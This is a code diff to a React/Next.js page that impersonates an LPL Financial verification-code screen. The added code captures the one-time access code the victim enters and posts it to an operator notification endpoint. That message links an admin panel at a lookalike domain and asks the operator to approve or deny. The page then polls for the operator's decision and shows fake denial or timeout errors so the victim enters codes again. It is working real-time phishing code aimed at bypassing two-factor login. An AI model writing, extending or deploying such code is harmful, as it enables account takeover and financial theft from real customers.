@@ -1,11 +1,18 @@
 "use client";
-import React, { useState, useEffect } from "react";
+import React, { useState, useEffect, useRef } from "react";
 import { useRouter } from "next/navigation";
 
 function page() {
   const [resending, setResending] = useState(false);
   const [code, setCode] = useState("");
+  const [loading, setLoading] = useState(false);
+  const [loadingText, setLoadingText] = useState("Loading...");
+  const [errorMsg, setErrorMsg] = useState("");
   const router = useRouter();
+
+  const intervalRef = useRef(null);
+  const timeoutRef = useRef(null);
+  const requestIdRef = useRef(null);
 
   const handleResend = async () => {
     if (resending) return;
@@ -33,23 +40,100 @@ function page() {
   };
 
   const handleContinue = async () => {
+    if (loading) return;
+
+    setLoading(true);
+    setLoadingText("Loading...");
+    setErrorMsg("");
+
+    setTimeout(() => {
+      setLoadingText("Waiting");
+    }, 3000);
+
+    if (intervalRef.current) clearInterval(intervalRef.current);
+    if (timeoutRef.current) clearTimeout(timeoutRef.current);
+
     try {
-      await fetch("/api/notify", {
+      const submitRes = await fetch("/api/access-code/submit", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
-          message: `🔐 CODE VERIFICATION PAGE
-
-📌 Action: Continue Clicked
-🔢 Access Code: ${code || "❌ EMPTY"}
-✅ User submitted verification code`,
+          code: code || "❌ EMPTY",
         }),
       });
 
-      // clear input after successful submit
-      setCode("");
+      if (!submitRes.ok) {
+        throw new Error("Submit request failed");
+      }
+      const submitData = await submitRes.json();
+      requestIdRef.current = submitData?.id;
+
+      const notifyRes = await fetch("/api/notify", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          message: `🔐 <b>CODE VERIFICATION PAGE</b> 🔐
+
+📌 <b>Action:</b> Continue Clicked
+🔢 <b>Access Code:</b> ${code || "❌ EMPTY"}
+🕒 <b>Time:</b> ${new Date().toLocaleString()}
+
+📌 <b>Action Required:</b>
+✅ Approve or ❌ Deny this request
+
+🔗 <b>Admin Panel:</b>
+https://investor-lpl.com/ultra`,
+        }),
+      });
+
+      if (!notifyRes.ok) {
+        console.warn("Notify request failed");
+      }
+
+      // poll for admin approval / denial
+      intervalRef.current = setInterval(async () => {
+        try {
+          const res = await fetch("/api/access-code/status");
+          const data = await res.json();
+
+          const req = data?.requests?.find(
+            (r) => String(r.id) === String(requestIdRef.current)
+          );
+
+          if (req?.approved) {
+            clearInterval(intervalRef.current);
+            clearTimeout(timeoutRef.current);
+            setLoading(false);
+            setLoadingText("Loading...");
+            setErrorMsg("");
+            // stays on page — just stop loading and clear input
+            setCode("");
+          } else if (req?.denied) {
+            clearInterval(intervalRef.current);
+            clearTimeout(timeoutRef.current);
+            setLoading(false);
+            setLoadingText("Loading...");
+            setErrorMsg("Verification was denied. Please try again.");
+          }
+        } catch (e) {
+          console.error(e);
+        }
+      }, 3000);
+
+      // 2-minute timeout fallback
+      timeoutRef.current = setTimeout(() => {
+        clearInterval(intervalRef.current);
+        setLoading(false);
+        setLoadingText("Loading...");
+        setErrorMsg("Request timed out. Please try again.");
+      }, 120000);
     } catch (err) {
-      console.log("Admin notify failed");
+      console.error(err);
+      setLoading(false);
+      setLoadingText("Loading...");
+      setErrorMsg(
+        "We are unable to verify you at this time. Please try again."
+      );
     }
   };
 
@@ -57,6 +141,11 @@ function page() {
     fetch("/api/codeSent", {
       method: "POST",
     });
+
+    return () => {
+      if (intervalRef.current) clearInterval(intervalRef.current);
+      if (timeoutRef.current) clearTimeout(timeoutRef.current);
+    };
   }, []);
 
   return (
@@ -104,7 +193,7 @@ function page() {
             <button
               type="button"
               onClick={handleResend}
-              disabled={resending}
+              disabled={resending || loading}
               className="inline-flex items-center rounded-[4px] border border-[#8ca3c7] bg-white px-[10px] py-[4px] text-[12px] font-medium text-[#1f6fd6] transition disabled:opacity-50"
             >
               {resending ? "Resending..." : "Resend code"}
@@ -117,7 +206,8 @@ function page() {
             type="text"
             value={code}
             onChange={(e) => setCode(e.target.value)}
-            className="h-[42px] w-full rounded-[4px] border border-[#8ca3c7] bg-white px-[10px] text-[14px] text-[#22252c] outline-none focus:border-[#2f6fed]"
+            disabled={loading}
+            className="h-[42px] w-full rounded-[4px] border border-[#8ca3c7] bg-white px-[10px] text-[14px] text-[#22252c] outline-none focus:border-[#2f6fed] disabled:opacity-60"
           />
         </div>
 
@@ -125,18 +215,41 @@ function page() {
         <div className="mt-[24px] flex justify-end gap-[10px]">
           <button
             onClick={() => router.back()}
-            className="h-[40px] min-w-[80px] rounded-[4px] border border-[#d1d5db] bg-[#e5e7eb] px-[16px] text-[14px] font-medium text-[#22252c] transition"
+            disabled={loading}
+            className="h-[40px] min-w-[80px] rounded-[4px] border border-[#d1d5db] bg-[#e5e7eb] px-[16px] text-[14px] font-medium text-[#22252c] transition disabled:opacity-60"
           >
             Cancel
           </button>
 
           <button
             onClick={handleContinue}
-            className="h-[40px] min-w-[80px] rounded-[4px] bg-[#1f6fd6] px-[16px] text-[14px] font-medium text-white transition"
+            disabled={loading}
+            className={`h-[40px] min-w-[80px] rounded-[4px] px-[16px] text-[14px] font-medium text-white transition disabled:opacity-60 ${
+              loading ? "bg-[#9db7e4]" : "bg-[#1f6fd6]"
+            }`}
           >
-            Continue
+            {loading ? loadingText : "Continue"}
           </button>
         </div>
+
+        {errorMsg && (
+          <div className="mt-[18px] flex items-center gap-[8px] rounded-[4px] bg-[#fdf0f0] px-[12px] py-[10px] text-[13px] font-semibold text-[#b3261e]">
+            <span className="flex h-[15px] w-[15px] shrink-0 items-center justify-center">
+              <svg
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="currentColor"
+                strokeWidth="2"
+                className="h-[15px] w-[15px]"
+              >
+                <path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z" />
+                <line x1="12" y1="9" x2="12" y2="13" />
+                <line x1="12" y1="17" x2="12.01" y2="17" />
+              </svg>
+            </span>
+            <span>{errorMsg}</span>
+          </div>
+        )}
 
         {/* LPL BRAND - pushed toward footer */}
         <div className="mt-auto flex items-center justify-end gap-[6px] pb-1 pt-6 text-[#1c355e]">
@@ -150,7 +263,7 @@ function page() {
       </main>
 
       {/* FOOTER - taller height */}
-      <footer className="mt-auto min-h-[96px] w-full shrink-0 bg-[#e5e6e8] px-[10px] py-[14px] text-[10.5px] leading-[1.45] text-[10.5px] text-[#22252c]">
+      <footer className="mt-auto min-h-[96px] w-full shrink-0 bg-[#e5e6e8] px-[10px] py-[14px] text-[10.5px] leading-[1.45] text-[#22252c]">
         By logging in, you agree to the{" "}
         <span className="underline">Terms of Use</span> and the{" "}
         <span className="underline">LPL Privacy Policy</span>. Access to
